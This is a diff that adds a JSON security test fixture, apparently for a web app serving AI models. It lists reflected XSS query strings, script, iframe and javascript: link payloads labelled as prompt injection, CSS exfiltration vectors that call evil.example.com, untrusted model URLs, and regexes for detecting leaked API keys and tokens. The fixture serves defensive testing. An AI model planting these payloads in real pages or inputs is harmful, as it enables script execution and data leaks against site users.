@@ -1,0 +1,33 @@
+{
+  "version": "1.0.0",
+  "name": "security",
+  "reflectedXssQueries": [
+    "?role=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E",
+    "?model=%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+    "?seed=javascript%3Aalert(1)",
+    "?variantSeed=1%3Csvg%20onload%3Dalert(1)%3E"
+  ],
+  "promptInjectionPayloads": [
+    "<script>alert(1)</script>",
+    "<iframe src=\"https://evil.example.com\"></iframe>",
+    "<img src=\"x\" onerror=\"alert(1)\">",
+    "[click](javascript:alert(1))",
+    "[phish](vbscript:msgbox(1))"
+  ],
+  "cssExfiltrationVectors": [
+    "@import url('https://evil.example.com/leak.css');",
+    "body { background-image: url(https://evil.example.com/track.png); }",
+    "div { width: expression(alert(1)); }"
+  ],
+  "untrustedModelUrls": [
+    "http://evil.example.com/model.bin",
+    "javascript:alert(1)",
+    "https://untrusted.example.org/weights/model"
+  ],
+  "secretPatterns": [
+    { "name": "OpenAI / Stripe-style key", "regex": "\\bsk-[A-Za-z0-9]{20,}\\b" },
+    { "name": "Google API key", "regex": "\\bAIza[0-9A-Za-z_-]{20,}\\b" },
+    { "name": "GitHub PAT", "regex": "\\bghp_[A-Za-z0-9]{20,}\\b" },
+    { "name": "Hugging Face token", "regex": "\\bhf_[A-Za-z0-9]{20,}\\b" }
+  ]
+}
